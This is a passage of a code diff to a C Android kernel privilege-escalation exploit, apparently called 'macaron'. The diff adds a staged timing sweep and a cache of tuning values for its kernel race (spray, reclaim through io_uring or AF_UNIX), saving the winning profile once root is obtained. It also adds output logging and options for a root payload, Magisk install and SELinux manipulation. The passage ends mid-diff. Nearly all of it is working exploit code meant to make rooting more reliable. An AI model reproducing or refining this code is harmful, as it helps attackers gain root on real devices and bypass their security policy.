@@ -120,6 +120,9 @@ extern const unsigned char _binary_postex_sh_end[];
 #define POSTEX_DONE_PATH       "/data/local/tmp/postex_done"
 #define POSTEX_PM_OUT_PATH     "/data/local/tmp/postex_pm_out"
 #define SL_RESULT_PATH         "/data/local/tmp/sl_result"
+#define TUNE_CACHE_PATH        "/data/local/tmp/macaron_tune.json"
+#define TUNE_CACHE_SCHEMA      1
+#define TUNE_STAGE_COUNT       4
 
 #define MAX_POOL 2048
 #define MAX_SPRAY 32
@@ -128,6 +131,14 @@ enum reclaim_mode {
 	RECLAIM_AUTO = 0,
 	RECLAIM_IO_URING = 1,
 	RECLAIM_AF_UNIX = 2,
+};
+
+struct tune_stage {
+	const char *name;
+	uint64_t timer_ns;
+	uint64_t spin_base_ns;
+	uint64_t spin_step_ns;
+	uint64_t spin_period;
 };
 
 /* ------------------------------------------------------------------ */
@@ -249,6 +260,27 @@ static int g_cap_signal_cap = -1;
 static volatile int g_stop;
 static int g_tfd = -1;
 static int g_txfd = -1;
+
+/* tuning cache / staged timing sweep */
+static int g_tune;
+static int g_no_cache;
+static int g_cache_loaded;
+static uid_t g_launch_uid;
+static uint64_t g_launch_cpu_mask;
+static const char *g_profile_source = "target";
+static int g_tune_stage_count = 1;
+static int g_tune_stage_idx;
+static int g_tune_frozen_stage = -1;
+static uint64_t g_tune_stage_start;
+static uint64_t g_tune_stage_ends[TUNE_STAGE_COUNT];
+static struct tune_stage g_tune_stages[TUNE_STAGE_COUNT];
+static int g_phase1_attempt = -1;
+static uint64_t g_winning_timer_ns;
+static uint64_t g_winning_spin_ns;
+
+/* optional output tee */
+static int g_log_active;
+static char g_log_path[PATH_MAX];
 
 /* race coordination */
 static volatile int g_cur_fd = -1;
@@ -958,6 +990,551 @@ static int load_embedded_target(void)
 	return -1;
 }
 #endif /* MACARON_EMBEDDED_TARGETS */
+
+/* ------------------------------------------------------------------ */
+/* tuning cache, staged timing sweep, and optional output tee          */
+/* ------------------------------------------------------------------ */
+
+static int write_all_fd(int fd, const void *data, size_t len)
+{
+	const unsigned char *p = data;
+	size_t off = 0;
+
+	while (off < len) {
+		ssize_t n = write(fd, p + off, len - off);
+
+		if (n < 0) {
+			if (errno == EINTR)
+				continue;
+			return -1;
+		}
+		if (n == 0)
+			return -1;
+		off += (size_t)n;
+	}
+	return 0;
+}
+
+static int cache_get_u64(const char *json, const char *path, uint64_t *out)
+{
+	char buf[160];
+	char *end = NULL;
+	unsigned long long v;
+
+	if (json_get(json, path, buf, sizeof(buf)) != 0)
+		return -1;
+	errno = 0;
+	v = strtoull(buf, &end, 0);
+	if (errno || end == buf || (end && *end))
+		return -1;
+	*out = (uint64_t)v;
+	return 0;
+}
+
+static int capture_launch_context(void)
+{
+	cpu_set_t set;
+	int cpu;
+
+	g_launch_uid = getuid();
+	g_launch_cpu_mask = 0;
+	CPU_ZERO(&set);
+	if (sched_getaffinity(0, sizeof(set), &set) != 0) {
+		fprintf(stderr, "[!] sched_getaffinity failed: %s\n",
+			strerror(errno));
+		return -1;
+	}
+	for (cpu = 0; cpu < 64 && cpu < CPU_SETSIZE; cpu++) {
+		if (CPU_ISSET(cpu, &set))
+			g_launch_cpu_mask |= 1ULL << cpu;
+	}
+	return 0;
+}
+
+static int launch_cpu_mask_ok(void)
+{
+	const uint64_t need = (1ULL << 2) | (1ULL << 3) |
+			      (1ULL << 4) | (1ULL << 5);
+
+	return (g_launch_cpu_mask & need) == need;
+}
+
+static uint64_t sat_add_u64(uint64_t a, uint64_t b)
+{
+	return a > UINT64_MAX - b ? UINT64_MAX : a + b;
+}
+
+static uint64_t tune_spin_last(uint64_t base, uint64_t step, uint64_t period)
+{
+	if (period <= 1 || step == 0)
+		return base;
+	if (period - 1 > (UINT64_MAX - base) / step)
+		return UINT64_MAX;
+	return base + (period - 1) * step;
+}
+
+static void tune_apply_stage(int idx)
+{
+	if (idx < 0 || idx >= g_tune_stage_count)
+		idx = 0;
+	g_timeout_ns = g_tune_stages[idx].timer_ns;
+	g_spin_base_ns = g_tune_stages[idx].spin_base_ns;
+	g_spin_step_ns = g_tune_stages[idx].spin_step_ns;
+	g_spin_period = g_tune_stages[idx].spin_period;
+	g_tune_stage_idx = idx;
+}
+
+static void tune_announce_stage(int idx)
+{
+	const struct tune_stage *s;
+	uint64_t start, end, last;
+
+	if (g_tune_stage_count <= 1 || idx < 0 || idx >= g_tune_stage_count)
+		return;
+	s = &g_tune_stages[idx];
+	start = idx == 0 ? 0 : g_tune_stage_ends[idx - 1];
+	end = g_tune_stage_ends[idx];
+	last = tune_spin_last(s->spin_base_ns, s->spin_step_ns, s->spin_period);
+	printf("[*] timing stage %d/%d '%s': attempts %llu-%llu (%llu), "
+	       "timer_ns=%llu spin=%llu..%llu step=%llu period=%llu, "
+	       "pool=%d scans=%d delay_us=%llu spray=%d\n",
+	       idx + 1, g_tune_stage_count, s->name,
+	       (unsigned long long)(start + 1),
+	       (unsigned long long)end,
+	       (unsigned long long)(end - start),
+	       (unsigned long long)s->timer_ns,
+	       (unsigned long long)s->spin_base_ns,
+	       (unsigned long long)last,
+	       (unsigned long long)s->spin_step_ns,
+	       (unsigned long long)s->spin_period,
+	       g_pool_n, g_scans,
+	       (unsigned long long)(g_close_delay_ns / 1000ULL), g_spray);
+}
+
+static void tune_setup_stages(int auto_stages)
+{
+	struct tune_stage *s0 = &g_tune_stages[0];
+	uint64_t total, step, base_high, low, high, cap, period;
+	uint64_t b1, b2, b3;
+
+	memset(g_tune_stages, 0, sizeof(g_tune_stages));
+	s0->name = "baseline";
+	s0->timer_ns = g_timeout_ns;
+	s0->spin_base_ns = g_spin_base_ns;
+	s0->spin_step_ns = g_spin_step_ns;
+	s0->spin_period = g_spin_period;
+	g_tune_stage_count = 1;
+	g_tune_stage_idx = 0;
+	g_tune_stage_start = 0;
+	g_tune_frozen_stage = -1;
+	if (!auto_stages || g_max_attempts < 4) {
+		g_tune_stage_ends[0] =
+			g_max_attempts > 0 ? (uint64_t)g_max_attempts : 0;
+		return;
+	}
+
+	/* Stage 1: widen the spin window while keeping the baseline timer. */
+	step = g_spin_step_ns ? g_spin_step_ns : 25;
+	base_high = g_spin_base_ns;
+	if (g_spin_period > 1 && g_spin_step_ns > 0 &&
+	    (g_spin_period - 1) <=
+		    (UINT64_MAX - g_spin_base_ns) / g_spin_step_ns)
+		base_high += (g_spin_period - 1) * g_spin_step_ns;
+	low = g_spin_base_ns > 1500 ? g_spin_base_ns - 1500 : 0;
+	high = sat_add_u64(base_high, 500);
+	cap = sat_add_u64(g_timeout_ns, 500);
+	if (high > cap)
+		high = cap;
+	if (high < low)
+		high = low;
+	period = (high - low) / step + 1;
+	if (period < 1)
+		period = 1;
+	if (period > 1024)
+		period = 1024;
+	g_tune_stages[1] = (struct tune_stage){
+		"wide-spin", g_timeout_ns, low, step, period
+	};
+	/*
+	 * The long-timer stages cover the 4.19 family (the validated Q2 window
+	 * lives at timer=8000, spin=6000..6300), and give 5.10 units a wider
+	 * timer base with a large spin window.  They leave pool/scans/spray and
+	 * all target offsets untouched.
+	 */
+	g_tune_stages[2] = (struct tune_stage){
+		"long-timer", 8000, 4000, 25, 169
+	};
+	g_tune_stages[3] = (struct tune_stage){
+		"long-timer-wide", 8000, 2000, 25, 249
+	};
+	g_tune_stage_count = TUNE_STAGE_COUNT;
+
+	total = (uint64_t)g_max_attempts;
+	b1 = total * 15 / 100;
+	b2 = total * 40 / 100;
+	b3 = total * 80 / 100;
+	if (b1 < 1)
+		b1 = 1;
+	if (b2 < b1 + 1)
+		b2 = b1 + 1;
+	if (b3 < b2 + 1)
+		b3 = b2 + 1;
+	if (b3 >= total) {
+		b3 = total - 1;
+		if (b2 >= b3)
+			b2 = b3 - 1;
+		if (b1 >= b2)
+			b1 = b2 - 1;
+	}
+	g_tune_stage_ends[0] = b1;
+	g_tune_stage_ends[1] = b2;
+	g_tune_stage_ends[2] = b3;
+	g_tune_stage_ends[3] = total;
+}
+
+static int tune_select_stage(int overall_attempt)
+{
+	int idx = g_tune_stage_idx;
+	uint64_t at = (uint64_t)overall_attempt;
+
+	if (g_tune_stage_count <= 1)
+		return 0;
+	while (idx + 1 < g_tune_stage_count &&
+	       at >= g_tune_stage_ends[idx])
+		idx++;
+	if (idx != g_tune_stage_idx) {
+		g_tune_stage_start = at;
+		tune_apply_stage(idx);
+		tune_announce_stage(idx);
+	}
+	return g_tune_stage_idx;
+}
+
+static int load_tune_cache(void)
+{
+	char *json = read_text_file(TUNE_CACHE_PATH);
+	char target[96] = {0};
+	char build[64] = {0};
+	char kernel[96] = {0};
+	char reclaim[32] = {0};
+	char cpus[64] = {0};
+	uint64_t schema = 0, uid = 0, mask = 0;
+	uint64_t timer = 0, sbase = 0, sstep = 0, speriod = 0;
+	uint64_t del_us = 0, pool = 0, scans = 0, spray = 0;
+	char *end = NULL;
+	const char *why = NULL;
+
+	if (!json) {
+		if (g_verbose)
+			printf("[*] tuning cache: none at %s\n", TUNE_CACHE_PATH);
+		return -1;
+	}
+	if (cache_get_u64(json, "schema", &schema) != 0 ||
+	    schema != TUNE_CACHE_SCHEMA) {
+		why = "schema mismatch";
+		goto ignore;
+	}
+	if (json_get(json, "target", target, sizeof(target)) != 0 ||
+	    strcmp(target, g_t.name)) {
+		why = "target mismatch";
+		goto ignore;
+	}
+	if (json_get(json, "build_incremental", build, sizeof(build)) != 0 ||
+	    strcmp(build, g_t.build_incremental)) {
+		why = "device build mismatch";
+		goto ignore;
+	}
+	if (json_get(json, "kernel_release", kernel, sizeof(kernel)) != 0 ||
+	    strcmp(kernel, g_t.kernel_release)) {
+		why = "kernel release mismatch";
+		goto ignore;
+	}
+	if (json_get(json, "reclaim", reclaim, sizeof(reclaim)) != 0 ||
+	    strcmp(reclaim, reclaim_name(g_reclaim_mode))) {
+		why = "reclaim mode mismatch";
+		goto ignore;
+	}
+	if (json_get(json, "cpus_allowed", cpus, sizeof(cpus)) != 0) {
+		why = "missing cpus_allowed";
+		goto ignore;
+	}
+	errno = 0;
+	mask = strtoull(cpus, &end, 16);
+	if (errno || end == cpus || (end && *end)) {
+		why = "bad cpus_allowed";
+		goto ignore;
+	}
+	if (mask != g_launch_cpu_mask) {
+		why = "allowed CPU mask changed";
+		goto ignore;
+	}
+	if (cache_get_u64(json, "uid", &uid) != 0 ||
+	    uid != (uint64_t)g_launch_uid) {
+		why = "launch uid changed";
+		goto ignore;
+	}
+	if (cache_get_u64(json, "timer_ns", &timer) != 0 ||
+	    cache_get_u64(json, "spin_base_ns", &sbase) != 0 ||
+	    cache_get_u64(json, "spin_step_ns", &sstep) != 0 ||
+	    cache_get_u64(json, "spin_period", &speriod) != 0 ||
+	    cache_get_u64(json, "close_delay_us", &del_us) != 0 ||
+	    cache_get_u64(json, "pool", &pool) != 0 ||
+	    cache_get_u64(json, "scans", &scans) != 0 ||
+	    cache_get_u64(json, "spray", &spray) != 0) {
+		why = "missing or invalid numeric field";
+		goto ignore;
+	}
+	if (timer < 100 || timer > 1000000 ||
+	    sbase > 1000000 || sstep < 1 || sstep > 1000000 ||
+	    speriod < 1 || speriod > 4096 ||
+	    del_us < 1 || del_us > 2000 ||
+	    pool < 64 || pool > MAX_POOL || scans > 448 ||
+	    spray < 1 || spray > MAX_SPRAY) {
+		why = "parameter out of range";
+		goto ignore;
+	}
+	if (speriod > 1) {
+		if (sstep > (UINT64_MAX - sbase) / (speriod - 1)) {
+			why = "spin window overflow";
+			goto ignore;
+		}
+		if (sbase + (speriod - 1) * sstep > 2000000) {
+			why = "spin window too large";
+			goto ignore;
+		}
+	}
+
+	g_timeout_ns = timer;
+	g_spin_base_ns = sbase;
+	g_spin_step_ns = sstep;
+	g_spin_period = speriod;
+	g_close_delay_ns = del_us * 1000ULL;
+	g_pool_n = (int)pool;
+	g_scans = (int)scans;
+	g_spray = (int)spray;
+	g_cache_loaded = 1;
+	printf("[+] tuning cache loaded: %s (timer_ns=%llu spin=%llu..%llu "
+	       "step=%llu period=%llu pool=%llu scans=%llu delay_us=%llu "
+	       "spray=%llu)\n", TUNE_CACHE_PATH,
+	       (unsigned long long)timer,
+	       (unsigned long long)sbase,
+	       (unsigned long long)tune_spin_last(sbase, sstep, speriod),
+	       (unsigned long long)sstep,
+	       (unsigned long long)speriod,
+	       (unsigned long long)pool,
+	       (unsigned long long)scans,
+	       (unsigned long long)del_us,
+	       (unsigned long long)spray);
+	free(json);
+	return 0;
+
+ignore:
+	fprintf(stderr, "[!] tuning cache ignored (%s): %s\n",
+		why ? why : "invalid", TUNE_CACHE_PATH);
+	free(json);
+	return -1;
+}
+
+static int save_tune_cache(void)
+{
+	char buf[2048];
+	char tmp[PATH_MAX];
+	int n, fd;
+	int idx = g_tune_stage_idx;
+	const char *stage = "baseline";
+	const struct tune_stage *ws;
+	uint64_t spin_last;
+
+	if (g_no_cache)
+		return 0;
+	if (idx < 0 || idx >= g_tune_stage_count)
+		idx = 0;
+	ws = &g_tune_stages[idx];
+	if (ws->name)
+		stage = ws->name;
+	spin_last = tune_spin_last(ws->spin_base_ns, ws->spin_step_ns,
+				   ws->spin_period);
+	n = snprintf(buf, sizeof(buf),
+		"{\n"
+		"  \"schema\": %d,\n"
+		"  \"target\": \"%s\",\n"
+		"  \"build_incremental\": \"%s\",\n"
+		"  \"kernel_release\": \"%s\",\n"
+		"  \"reclaim\": \"%s\",\n"
+		"  \"uid\": %llu,\n"
+		"  \"cpus_allowed\": \"%llx\",\n"
+		"  \"timer_ns\": %llu,\n"
+		"  \"spin_base_ns\": %llu,\n"
+		"  \"spin_step_ns\": %llu,\n"
+		"  \"spin_period\": %llu,\n"
+		"  \"close_delay_us\": %llu,\n"
+		"  \"pool\": %d,\n"
+		"  \"scans\": %d,\n"
+		"  \"spray\": %d,\n"
+		"  \"stage\": \"%s\",\n"
+		"  \"stage_index\": %d,\n"
+		"  \"phase1_attempt\": %d,\n"
+		"  \"winning_timer_ns\": %llu,\n"
+		"  \"winning_spin_ns\": %llu,\n"
+		"  \"saved_epoch\": %llu\n"
+		"}\n",
+		TUNE_CACHE_SCHEMA,
+		g_t.name, g_t.build_incremental, g_t.kernel_release,
+		reclaim_name(g_reclaim_mode),
+		(unsigned long long)g_launch_uid,
+		(unsigned long long)g_launch_cpu_mask,
+		(unsigned long long)ws->timer_ns,
+		(unsigned long long)ws->spin_base_ns,
+		(unsigned long long)ws->spin_step_ns,
+		(unsigned long long)ws->spin_period,
+		(unsigned long long)(g_close_delay_ns / 1000ULL),
+		g_pool_n, g_scans, g_spray,
+		stage, idx, g_phase1_attempt,
+		(unsigned long long)g_winning_timer_ns,
+		(unsigned long long)g_winning_spin_ns,
+		(unsigned long long)time(NULL));
+	if (n < 0 || (size_t)n >= sizeof(buf)) {
+		fprintf(stderr, "[!] tuning cache JSON is too large\n");
+		return -1;
+	}
+	snprintf(tmp, sizeof(tmp), "%s.tmp.%d", TUNE_CACHE_PATH, (int)getpid());
+	unlink(tmp);
+	fd = open(tmp, O_WRONLY | O_CREAT | O_EXCL | O_NOFOLLOW, 0644);
+	if (fd < 0) {
+		fprintf(stderr, "[!] cannot create tuning cache %s: %s\n",
+			tmp, strerror(errno));
+		return -1;
+	}
+	if (write_all_fd(fd, buf, (size_t)n) != 0 ||
+	    fchmod(fd, 0644) != 0 || fsync(fd) != 0) {
+		fprintf(stderr, "[!] cannot write tuning cache %s: %s\n",
+			tmp, strerror(errno));
+		close(fd);
+		unlink(tmp);
+		return -1;
+	}
+	close(fd);
+	if (rename(tmp, TUNE_CACHE_PATH) != 0) {
+		fprintf(stderr, "[!] cannot install tuning cache %s: %s\n",
+			TUNE_CACHE_PATH, strerror(errno));
+		unlink(tmp);
+		return -1;
+	}
+	printf("[+] tuning cache written: %s (stage=%s timer_ns=%llu "
+	       "spin=%llu..%llu step=%llu period=%llu pool=%d scans=%d "
+	       "delay_us=%llu spray=%d phase1_attempt=%d)\n",
+	       TUNE_CACHE_PATH, stage,
+	       (unsigned long long)ws->timer_ns,
+	       (unsigned long long)ws->spin_base_ns,
+	       (unsigned long long)spin_last,
+	       (unsigned long long)ws->spin_step_ns,
+	       (unsigned long long)ws->spin_period,
+	       g_pool_n, g_scans,
+	       (unsigned long long)(g_close_delay_ns / 1000ULL),
+	       g_spray, g_phase1_attempt);
+	return 0;
+}
+
+static void build_auto_log_path(char *out, size_t n)
+{
+	char build[PROP_VALUE_MAX] = {0};
+	char safe[PROP_VALUE_MAX] = {0};
+	struct tm tm;
+	time_t now = time(NULL);
+	size_t i, j = 0;
+
+	__system_property_get("ro.build.version.incremental", build);
+	for (i = 0; build[i] && j + 1 < sizeof(safe); i++) {
+		unsigned char c = (unsigned char)build[i];
+
+		safe[j++] = ((c >= '0' && c <= '9') ||
+			     (c >= 'A' && c <= 'Z') ||
+			     (c >= 'a' && c <= 'z') ||
+			     c == '.' || c == '_' || c == '-') ? (char)c : '_';
+	}
+	safe[j] = 0;
+	if (!safe[0])
+		snprintf(safe, sizeof(safe), "unknown");
+	localtime_r(&now, &tm);
+	snprintf(out, n, "/data/local/tmp/macaron_%s_%04d%02d%02d-%02d%02d%02d_%d.log",
+		 safe, tm.tm_year + 1900, tm.tm_mon + 1, tm.tm_mday,
+		 tm.tm_hour, tm.tm_min, tm.tm_sec, (int)getpid());
+}
+
+static int start_log_tee(const char *path)
+{
+	int fd, p[2];
+	pid_t pid;
+
+	if (g_log_active)
+		return 0;
+	fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+	if (fd < 0) {
+		fprintf(stderr, "[!] cannot open log file %s: %s\n",
+			path, strerror(errno));
+		return -1;
+	}
+	if (pipe(p) != 0) {
+		fprintf(stderr, "[!] pipe for log tee failed: %s\n",
+			strerror(errno));
+		close(fd);
+		return -1;
+	}
+	fflush(NULL);
+	pid = fork();
+	if (pid < 0) {
+		fprintf(stderr, "[!] fork for log tee failed: %s\n",
+			strerror(errno));
+		close(p[0]);
+		close(p[1]);
+		close(fd);
+		return -1;
+	}
+	if (pid == 0) {
+		char buf[8192];
+		int log_ok = 1;
+		int out_ok = 1;
+
+		close(p[1]);
+		signal(SIGPIPE, SIG_IGN);
+		for (;;) {
+			ssize_t n = read(p[0], buf, sizeof(buf));
+
+			if (n < 0) {
+				if (errno == EINTR)
+					continue;
+				break;
+			}
+			if (n == 0)
+				break;
+			if (log_ok && write_all_fd(fd, buf, (size_t)n) != 0)
+				log_ok = 0;
+			if (out_ok &&
+			    write_all_fd(STDOUT_FILENO, buf, (size_t)n) != 0)
+				out_ok = 0;
+			if (!log_ok && !out_ok)
+				break;
+		}
+		fsync(fd);
+		close(fd);
+		close(p[0]);
+		_exit(0);
+	}
+	close(p[0]);
+	close(fd);
+	if (dup2(p[1], STDOUT_FILENO) < 0 ||
+	    dup2(p[1], STDERR_FILENO) < 0) {
+		fprintf(stderr, "[!] cannot redirect output to log tee: %s\n",
+			strerror(errno));
+		close(p[1]);
+		return -1;
+	}
+	close(p[1]);
+	g_log_active = 1;
+	snprintf(g_log_path, sizeof(g_log_path), "%s", path);
+	printf("[+] logging to %s\n", g_log_path);
+	return 0;
+}
 
 /* ------------------------------------------------------------------ */
 /* timing helpers                                                      */
@@ -1985,6 +2562,8 @@ static int make_attempt(int attempt)
 		    (uint64_t)(((uint32_t)attempt * 2654435761u) %
 			       (uint32_t)g_spin_period) * g_spin_step_ns;
 	g_timeout_ns_cur = g_timeout_ns;
+	g_bret = 0;
+	g_berrno = 0;
 	req = ++g_race_req;
 	__sync_synchronize();
 	t0 = rd_cnt();
@@ -2385,6 +2964,20 @@ static int root_payload(void)
 	return 1;
 }
 
+static int finish_with_root_payload(void)
+{
+	/*
+	 * Persist a tuning profile only once root is actually established.
+	 * --tune always saves; a normal run saves only if it had to fall back
+	 * past the baseline stage.  A failed sweep never touches the old cache.
+	 */
+	if (!g_no_cache && (g_tune || g_tune_stage_idx > 0)) {
+		if (save_tune_cache() != 0)
+			fprintf(stderr, "[!] tuning cache was not updated\n");
+	}
+	return root_payload();
+}
+
 /* ------------------------------------------------------------------ */
 /* CLI                                                                 */
 /* ------------------------------------------------------------------ */
@@ -2394,12 +2987,25 @@ static void usage(const char *p)
 	fprintf(stderr,
 		"usage: %s [-t <target.json|targets_dir>] [-a attempts] [-n pool] [-s scans]\n"
 		"          [-d delay_us] [-S spin_base] [-W spin_step] [-P spin_period]\n"
-		"          [-r spray] [-v] [-M|--magisk] [-c cmd] [-R] [-k kbase_hex] [-u uid]\n"
+		"          [-r spray] [-v] [--tune] [--no-cache] [-l FILE|--log FILE]\n"
+		"          [--auto-log] [-M|--magisk] [-c cmd] [-R] [-k kbase_hex] [-u uid]\n"
 		"          [--reclaim auto|io_uring|af_unix]\n"
 		"\n"
 		"  -t  target JSON file, or a directory of target JSONs (a directory is\n"
 		"      auto-filtered by ro.build.version.incremental).  If -t is omitted,\n"
 		"      the embedded target bundle is used, matched by the same build value.\n"
+		"  -a  maximum total attempts (default from the selected target JSON).\n"
+		"      With the staged sweep, stage budgets are percentages of this total.\n"
+		"  -v, --verbose  detailed diagnostics: effective tuning values, cache and\n"
+		"                 stage decisions, and periodic per-attempt timer/spin,\n"
+		"                 bouncer, bind and elapsed-time data.\n"
+		"  --tune         ignore any cached profile, run the staged timing sweep from\n"
+		"                 the target/CLI baseline, and save the winning profile to\n"
+		"                 " TUNE_CACHE_PATH " after root.\n"
+		"  --no-cache     do not load or save the tuning cache.\n"
+		"  -l, --log FILE tee all output (stdout+stderr and root-shell output) to FILE.\n"
+		"  --auto-log     tee all output to a timestamped file under /data/local/tmp;\n"
+		"                 the exact path is printed by the tool.\n"
 		"  --reclaim MODE auto (default) prefers the AF_UNIX stream 32 KB page-frag\n"
 		"                 reclaim and falls back to io_uring if it is unavailable;\n"
 		"                 io_uring/af_unix force a mode\n"
@@ -2409,12 +3015,29 @@ static void usage(const char *p)
 		"                 the reboot resets SELinux state)\n"
 		"  -c CMD         run CMD as root before Magisk/cleanup (debug)\n"
 		"  default        restore SELinux enforcing (normal policy reload + setenforce 1)\n"
-		"                 without rebooting\n",
+		"                 without rebooting\n"
+		"\n"
+		"  Without manual timing options, runs automatically widen the timing window\n"
+		"  if the baseline stage misses.  A valid cached profile is loaded by default;\n"
+		"  --tune starts a fresh sweep and refreshes it on success.\n",
 		p);
 }
 
 int main(int argc, char **argv)
 {
+	struct {
+		const char *log_path;
+		const char *run_cmd;
+		int auto_log, verbose, magisk, reboot, tune, no_cache;
+		int max_attempts, pool, scans, spray, drop_uid;
+		int has_max_attempts, has_pool, has_scans, has_spray;
+		int manual_timing;
+		uint64_t close_delay_ns, spin_base_ns, spin_step_ns, spin_period;
+		int has_close_delay, has_spin_base, has_spin_step;
+		int has_spin_period;
+		int reclaim_arg;
+		uint64_t kbase_override;
+	} cli;
 	pthread_t tb, tr, tbo, tc;
 	struct rlimit rl;
 	uint64_t t0;
@@ -2422,22 +3045,121 @@ int main(int argc, char **argv)
 	int phase2_start = -1;
 	int phase3_start = -1;
 	int root_rc = 0;
-	uint64_t kbase_override = 0;
+	int auto_stages;
 	const char *target_arg = NULL;
+	const char *cache_mode;
+	char auto_log_path[PATH_MAX] = {0};
 
+	setvbuf(stdout, NULL, _IONBF, 0);
+	if (capture_launch_context() != 0)
+		return 1;
+	memset(&cli, 0, sizeof(cli));
+	cli.drop_uid = -1;
+	cli.reclaim_arg = RECLAIM_AUTO;
 	for (i = 1; i < argc; i++) {
-		if ((!strcmp(argv[i], "-t") || !strcmp(argv[i], "--target")) &&
+		const char *a = argv[i];
+
+		if ((!strcmp(a, "-t") || !strcmp(a, "--target")) &&
 		    i + 1 < argc)
 			target_arg = argv[++i];
-		else if (!strcmp(argv[i], "-h") || !strcmp(argv[i], "--help")) {
+		else if (!strcmp(a, "-t") || !strcmp(a, "--target")) {
+			fprintf(stderr, "[-] -t requires a target JSON path or directory\n");
+			usage(argv[0]);
+			return 2;
+		} else if (!strcmp(a, "-a") && i + 1 < argc) {
+			cli.max_attempts = atoi(argv[++i]);
+			cli.has_max_attempts = 1;
+		} else if (!strcmp(a, "-n") && i + 1 < argc) {
+			cli.pool = atoi(argv[++i]);
+			cli.has_pool = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-s") && i + 1 < argc) {
+			cli.scans = atoi(argv[++i]);
+			cli.has_scans = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-d") && i + 1 < argc) {
+			cli.close_delay_ns = strtoull(argv[++i], NULL, 0) * 1000ULL;
+			cli.has_close_delay = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-S") && i + 1 < argc) {
+			cli.spin_base_ns = strtoull(argv[++i], NULL, 0);
+			cli.has_spin_base = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-W") && i + 1 < argc) {
+			cli.spin_step_ns = strtoull(argv[++i], NULL, 0);
+			cli.has_spin_step = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-P") && i + 1 < argc) {
+			cli.spin_period = strtoull(argv[++i], NULL, 0);
+			cli.has_spin_period = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "-r") && i + 1 < argc) {
+			cli.spray = atoi(argv[++i]);
+			cli.has_spray = 1;
+			cli.manual_timing = 1;
+		} else if (!strcmp(a, "--reclaim") && i + 1 < argc) {
+			const char *m = argv[++i];
+
+			if (!strcmp(m, "auto"))
+				cli.reclaim_arg = RECLAIM_AUTO;
+			else if (!strcmp(m, "io_uring"))
+				cli.reclaim_arg = RECLAIM_IO_URING;
+			else if (!strcmp(m, "af_unix"))
+				cli.reclaim_arg = RECLAIM_AF_UNIX;
+			else {
+				fprintf(stderr, "[-] unknown --reclaim mode: %s\n", m);
+				return 2;
+			}
+		} else if (!strcmp(a, "-k") && i + 1 < argc) {
+			cli.kbase_override = strtoull(argv[++i], NULL, 16);
+		} else if (!strcmp(a, "-v") || !strcmp(a, "--verbose")) {
+			cli.verbose = 1;
+		} else if (!strcmp(a, "-u") && i + 1 < argc) {
+			cli.drop_uid = atoi(argv[++i]);
+		} else if (!strcmp(a, "-c") && i + 1 < argc) {
+			cli.run_cmd = argv[++i];
+		} else if (!strcmp(a, "-M") || !strcmp(a, "--magisk")) {
+			cli.magisk = 1;
+		} else if (!strcmp(a, "-R") || !strcmp(a, "--reboot")) {
+			cli.reboot = 1;
+		} else if (!strcmp(a, "--tune")) {
+			cli.tune = 1;
+		} else if (!strcmp(a, "--no-cache")) {
+			cli.no_cache = 1;
+		} else if ((!strcmp(a, "-l") || !strcmp(a, "--log")) &&
+			   i + 1 < argc) {
+			cli.log_path = argv[++i];
+		} else if (!strcmp(a, "--auto-log")) {
+			cli.auto_log = 1;
+		} else if (!strcmp(a, "-h") || !strcmp(a, "--help")) {
 			usage(argv[0]);
 			return 0;
-		} else if (!strcmp(argv[i], "-t") || !strcmp(argv[i], "--target")) {
-			fprintf(stderr, "[-] -t requires a target JSON path or directory\n");
+		} else {
 			usage(argv[0]);
 			return 2;
 		}
 	}
+	if (cli.auto_log && cli.log_path) {
+		fprintf(stderr, "[-] --auto-log and --log are mutually exclusive\n");
+		usage(argv[0]);
+		return 2;
+	}
+	g_verbose = cli.verbose;
+	g_tune = cli.tune;
+	g_no_cache = cli.no_cache;
+	if (cli.log_path)
+		start_log_tee(cli.log_path);
+	else if (cli.auto_log) {
+		build_auto_log_path(auto_log_path, sizeof(auto_log_path));
+		start_log_tee(auto_log_path);
+	}
+	if (g_verbose) {
+		printf("[*] launch: uid=%d cpus_allowed=%#llx verbose=1 tune=%d "
+		       "no_cache=%d\n", (int)g_launch_uid,
+		       (unsigned long long)g_launch_cpu_mask,
+		       g_tune, g_no_cache);
+	}
+
 	if (!target_arg) {
 #if MACARON_EMBEDDED_TARGETS
 		if (load_embedded_target() != 0) {
@@ -2469,62 +3191,35 @@ int main(int argc, char **argv)
 	g_fake_page_size = g_t.fake_page_size;
 	g_slot_size = g_t.fake_slot_size;
 	g_attr_len = g_t.attr_len;
+	g_reclaim_arg = cli.reclaim_arg;
+	g_reclaim_mode = select_reclaim_mode(g_reclaim_arg, &g_t);
+	if (g_reclaim_mode < 0)
+		return 1;
 
-	for (i = 1; i < argc; i++) {
-		if ((!strcmp(argv[i], "-t") || !strcmp(argv[i], "--target")) &&
-		    i + 1 < argc) {
-			i++;
-		} else if (!strcmp(argv[i], "-a") && i + 1 < argc)
-			g_max_attempts = atoi(argv[++i]);
-		else if (!strcmp(argv[i], "-n") && i + 1 < argc)
-			g_pool_n = atoi(argv[++i]);
-		else if (!strcmp(argv[i], "-s") && i + 1 < argc)
-			g_scans = atoi(argv[++i]);
-		else if (!strcmp(argv[i], "-d") && i + 1 < argc)
-			g_close_delay_ns = strtoull(argv[++i], NULL, 0) * 1000ULL;
-		else if (!strcmp(argv[i], "-S") && i + 1 < argc)
-			g_spin_base_ns = strtoull(argv[++i], NULL, 0);
-		else if (!strcmp(argv[i], "-W") && i + 1 < argc)
-			g_spin_step_ns = strtoull(argv[++i], NULL, 0);
-		else if (!strcmp(argv[i], "-P") && i + 1 < argc)
-			g_spin_period = strtoull(argv[++i], NULL, 0);
-		else if (!strcmp(argv[i], "-r") && i + 1 < argc)
-			g_spray = atoi(argv[++i]);
-		else if (!strcmp(argv[i], "--reclaim") && i + 1 < argc) {
-			const char *m = argv[++i];
+	if (!cli.tune && !cli.no_cache)
+		load_tune_cache();
 
-			if (!strcmp(m, "auto"))
-				g_reclaim_arg = RECLAIM_AUTO;
-			else if (!strcmp(m, "io_uring"))
-				g_reclaim_arg = RECLAIM_IO_URING;
-			else if (!strcmp(m, "af_unix"))
-				g_reclaim_arg = RECLAIM_AF_UNIX;
-			else {
